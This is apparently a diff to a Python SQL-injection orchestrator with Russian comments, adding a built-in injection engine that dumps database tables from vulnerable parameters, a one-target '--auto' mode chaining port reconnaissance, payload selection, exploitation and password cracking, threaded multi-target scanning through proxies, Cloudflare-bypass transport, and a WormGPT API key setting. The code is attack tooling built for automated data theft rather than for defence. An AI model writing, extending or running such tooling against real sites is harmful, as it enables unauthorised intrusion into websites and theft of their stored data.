@@ -21,6 +21,13 @@ sqli_orchestrator.py — SQLi-оркестратор v3.0 (DISTRIBUTED FULL):
 C++ ядро (опционально, ускоряет в ~60 раз): python build_sqli_core.py
 """
 
+# --- SQLO v4: корень проекта в sys.path (запуск из любого cwd,
+#     включая deb/venv-установку `sqlo` и `python3 -m bin.sqlo_cli)
+import os as _os, sys as _sys
+_SQLO_ROOT = _os.path.dirname(_os.path.abspath(__file__))
+if _SQLO_ROOT not in _sys.path:
+    _sys.path.insert(0, _SQLO_ROOT)
+
 import argparse
 import concurrent.futures
 import datetime
@@ -1406,6 +1413,46 @@ def _run_exploit_for_orch(orch, rep, args) -> None:
     """Прогоняет активный dump по каждой находке, у которой есть шаблон."""
     if not rep.findings:
         return
+
+    # --- SQLO v4 (п.16): --own / --dump — собственный движок вместо/вместе
+    # с внешними бэкендами. request_cb оркестратора даёт CF-aware транспорт.
+    if getattr(args, "own", False) or getattr(args, "dump", False):
+        try:
+            from sqlo.core.own_sql import OwnSQLi, autodiscover_param
+        except ImportError as e:
+            log(f"[OWN] модуль недоступен: {e}")
+            return
+        dbms = getattr(rep, "dbms_detected", "") or ""
+        if dbms in ("", "unknown"):
+            dbms = "mysql"
+        f0 = rep.findings[0]
+        params = ([f0.param] if f0.param else
+                  autodiscover_param(orch.url))
+        for pname in params[:3]:
+            def _cb(method, url, data=None, cookies=None, _o=orch):
+                return _o.client.request(method, url, data=data,
+                                         cookies=cookies or _o.cookies or None)
+            eng = OwnSQLi(orch.url, pname, dbms=dbms,
+                          method=f0.method or "GET",
+                          post_data=orch.post_data,
+                          cookies=dict(orch.cookies or {}),
+                          request_cb=_cb, delay=orch.base_delay * 0.3,
+                          log=log)
+            try:
+                data = eng.dump(max_rows=getattr(args, "exploit_max_rows", 5),
+                                max_len=getattr(args, "exploit_max_len", 200))
+            except Exception as e:
+                log(f"[OWN] {pname}: движок упал: {e}")
+                rep.errors.append(f"own {pname}: {e}")
+                continue
+            rep.exploit_data.setdefault(dbms, []).append(
+                {"engine": "own_sql", "param": pname, **data})
+            if data.get("meta") or data.get("data"):
+                log(f"[OWN] {pname}: канал={data.get('channel')} "
+                    f"meta={list(data.get('meta', {}).keys())} "
+                    f"таблиц={len(data.get('tables', []))}")
+        return
+
     max_tables = getattr(args, "exploit_max_tables", 5)
     max_cols = getattr(args, "exploit_max_cols", 3)
     max_rows = getattr(args, "exploit_max_rows", 3)
@@ -3279,7 +3326,8 @@ def scan_target(args, url: str, idx: int, worm_key: str,
  if rep is None:
      rep = Report(target=url, errors=["orchestrator returned None"])
 
- if getattr(args, "exploit", False) and rep.findings:
+ if (getattr(args, "exploit", False) or getattr(args, "own", False)
+         or getattr(args, "dump", False)) and rep.findings:
      status_mgr.set_active(idx, "exploit")
      try:
          _run_exploit_for_orch(orch, rep, args)
@@ -3326,6 +3374,73 @@ def scan_target(args, url: str, idx: int, worm_key: str,
 
 
 
+# =============================================================================
+# SQLO v4 (п.16 ТЗ): --auto мост — запуск штатного пайплайна на целях,
+# найденных разведкой sqlo.core.auto.run_auto(). Ничего не дублирует:
+# переиспользует scan_target/BatchState/StatusManager как обычный main().
+# =============================================================================
+
+def main_auto_targets(args, targets: List[str], log=log) -> int:
+    """Прогнать список целей через стандартный батч-механику оркестратора.
+
+    Возвращает 0, если найдены уязвимости (для shell-интеграции), иначе 1.
+    """
+    global LOGGER
+    if LOGGER is None or not getattr(LOGGER, "log_path", ""):
+        LOGGER = Logger(log_dir=args.log_dir,
+                        max_bytes=args.log_max_mb * 1024 * 1024,
+                        max_segments=args.log_keep,
+                        retention_days=args.log_days)
+    targets = normalize_targets_parallel(list(dict.fromkeys(targets))) \
+        or list(dict.fromkeys(targets))
+    state = BatchState(args.state, targets)
+    backends = ["sqlmap"] if not args.no_sqlmap else []
+    if args.ghauri:
+        backends.append("ghauri")
+    log(f"[*] AUTO | Целей: {len(targets)} | Воркеров: {args.workers} | "
+        f"Бэкенды: {', '.join(backends) or 'own-only'}")
+    status_mgr = StatusManager(total_targets=len(targets),
+                               workers=args.workers)
+    status_mgr.start()
+    worm_key = args.worm_key or os.environ.get("WORMGPT_API_KEY", "")
+    proxies: List[str] = []
+    if args.proxy:
+        try:
+            with open(args.proxy) as fp:
+                proxies = [l.strip() for l in fp if l.strip()]
+        except OSError:
+            pass
+    all_reports: List[Report] = []
+    t0 = time.time()
+    try:
+        if len(targets) == 1:
+            all_reports.append(scan_target(args, targets[0], 1, worm_key,
+                                           proxies, state, status_mgr))
+        else:
+            with concurrent.futures.ThreadPoolExecutor(
+                    max_workers=args.workers) as pool:
+                futures = {pool.submit(scan_target, args, u, i + 1,
+                                       worm_key, proxies, state,
+                                       status_mgr): u
+                           for i, u in enumerate(targets)}
+                for fut in concurrent.futures.as_completed(futures):
+                    u = futures[fut]
+                    try:
+                        all_reports.append(fut.result())
+                    except Exception as e:
+                        log(f"[!] AUTO воркер для {u} упал: {e}")
+                        all_reports.append(Report(target=u,
+                                                  errors=[f"worker crash: {e}"]))
+    except KeyboardInterrupt:
+        log("\n[!] AUTO прервано (Ctrl+C). Используй --resume.")
+    finally:
+        status_mgr.stop()
+    vuln = sum(1 for r in all_reports if r.findings)
+    log(f"[AUTO][СВОДКА] Отсканировано: {len(all_reports)} | Уязвимых: {vuln} "
+        f"| Время: {time.time() - t0:.0f}s | Состояние: {state.summary()}")
+    return 0 if vuln else 1
+
+
 def main():
  ap = argparse.ArgumentParser(
  description="SQLi-оркестратор v3.0 DISTRIBUTED FULL: C++ ядро + "
@@ -3349,6 +3464,15 @@ def main():
  ap.add_argument("--state", default=STATE_FILENAME)
  ap.add_argument("--ghauri", action="store_true")
  ap.add_argument("--sqlninja", action="store_true")
+ # --- SQLO v4 (п.16 ТЗ): --auto / --own / --dump --------------------------
+ ap.add_argument("--auto", action="store_true",
+ help="Режим «для тупых»: одна цель (URL/IP/IP:port) — разведка портов,"
+ " параметры, CVE, tamper/payloads (ИИ или GitHub), эксплуатация, crack")
+ ap.add_argument("--own", action="store_true",
+ help="Собственный SQLi-движок sqlo.core.own_sql (без sqlmap/ghauri):"
+ " error/union/blind каналы")
+ ap.add_argument("--dump", action="store_true",
+ help="Активный дамп через собственный движок (--own подразумевается)")
  ap.add_argument("--burp", default="")
  ap.add_argument("--dojo", default="")
  ap.add_argument("--dojo-eng", type=int, default=0)
@@ -3411,9 +3535,52 @@ def main():
  help="Redis URL: режим ДИСПЕТЧЕРА (пуш целей в очередь)")
  ap.add_argument("--redis-worker", default="",
  help="Redis URL: режим ВОРКЕРА (тянет цели из очереди)")
+ # --- SQLO v4 (п.5): выбор режима CLI/GUI ---------------------------------
+ ap.add_argument("--gui", action="store_true",
+ help="Запустить графический интерфейс (Tkinter)")
+ ap.add_argument("--cli", action="store_true",
+ help="Форсировать CLI-режим без вопроса о GUI")
+ ap.add_argument("--no-gui", dest="gui", action="store_false",
+ help="Отключить GUI-режим полностью (alias --cli)")
+ ap.add_argument("--new-window", action="store_true",
+ help="Открыть выполнение в новом окне терминала (Linux/WSL/Windows, п.4)")
  ap.add_argument("--version", action="version",
  version=f"%(prog)s {__version__}")
  args = ap.parse_args()
+
+ # --- SQLO v4 (п.4): --new-window — перезапуск себя в новой консоли ------
+ if getattr(args, "new_window", False):
+     from sqlo.tools.window import spawn_new_terminal
+     argv = [a for a in sys.argv[1:] if a != "--new-window"]
+     rc = spawn_new_terminal(argv)
+     if rc is None:
+         log("[-] Не удалось открыть новое окно — работаю в текущем.")
+     else:
+         sys.exit(rc)
+
+ # --- SQLO v4 (п.5/п.16): бренд-баннер + выбор режима CLI/GUI --------------
+ # --no-gui/--cli форсируют CLI; --gui запускает GUI и завершает main();
+ # интерактивный вопрос — только на TTY без явного флага (иначе CLI молча).
+ if not getattr(args, "no_gui", False) and not getattr(args, "cli", False):
+     try:
+         from sqlo.brand import print_banner
+         print_banner(__version__)
+     except Exception:
+         pass
+     if getattr(args, "gui", False):
+         from sqlo.ui.app import run_gui
+         sys.exit(run_gui(argv=sys.argv[1:]))
+     if sys.stdin.isatty() and not (args.url or args.list or args.search
+                                    or args.redis or args.redis_worker
+                                    or args.check_tools):
+         try:
+             _mode = input("[SQLO] Режим: (G)UI / (C)LI [по умолчанию C]: ")\
+                 .strip().lower()
+         except (EOFError, KeyboardInterrupt):
+             _mode = ""
+         if _mode.startswith("g"):
+             from sqlo.ui.app import run_gui
+             sys.exit(run_gui(argv=sys.argv[1:]))
 
  # --- режимы Redis ---
  if args.redis or args.redis_worker:
@@ -3512,19 +3679,30 @@ def main():
          LOGGER.close()
      return
  # --- обычный режим ---
+ # SQLO v4 (п.16): --auto — одна цель (URL/IP/IP:port), весь цикл делает
+ # sqlo.core.auto.run_auto() поверх штатных функций оркестратора.
+ if getattr(args, "auto", False):
+     if not args.url:
+         ap.error("--auto требует цель: sqlo <URL|IP|IP:port> --auto")
+     from sqlo.core.auto import run_auto as _run_auto
+     _rc = _run_auto(args.url, args, log=log)
+     LOGGER.close()
+     sys.exit(_rc)
+ # --- SQLO v4 (п.17): валидация аргументов — плоская, без мёртвого кода ---
  if not args.url and not args.list and not args.search:
      ap.error("Укажи URL, --list файл или --search")
-     if args.dojo and not args.dojo_eng:
-         ap.error("--dojo требует --dojo-eng <engagement_id>")
-         if args.dojo and not os.environ.get("DOJO_API_KEY"):
-             print("[-] --dojo требует DOJO_API_KEY в окружении.")
-             sys.exit(1)
-             if args.nessus and not (os.environ.get("NESSUS_ACCESS_KEY")
-             and os.environ.get("NESSUS_SECRET_KEY")):
-                 print("[-] --nessus требует NESSUS_ACCESS_KEY и NESSUS_SECRET_KEY.")
-                 sys.exit(1)
-             if not HAS_CFFI:
-                 print("[!] Совет: pip install curl_cffi — сильнее обход Cloudflare.\n")
+ if args.dojo and not args.dojo_eng:
+     ap.error("--dojo требует --dojo-eng <engagement_id>")
+ if args.dojo and not os.environ.get("DOJO_API_KEY"):
+     print("[-] --dojo требует DOJO_API_KEY в окружении.")
+     sys.exit(1)
+ if args.nessus and not (os.environ.get("NESSUS_ACCESS_KEY")
+                         and os.environ.get("NESSUS_SECRET_KEY")):
+     print("[-] --nessus требует NESSUS_ACCESS_KEY и NESSUS_SECRET_KEY.")
+     sys.exit(1)
+ if not HAS_CFFI:
+     log("[i] curl_cffi не установлен — CF-обход в сниженном режиме "
+         "(`pip install curl_cffi`).")
 
  log(f"Лог: {LOGGER.log_path} (ротация {args.log_max_mb} МБ, сжатие gz, "
  f"хранение {args.log_days} дн.)")
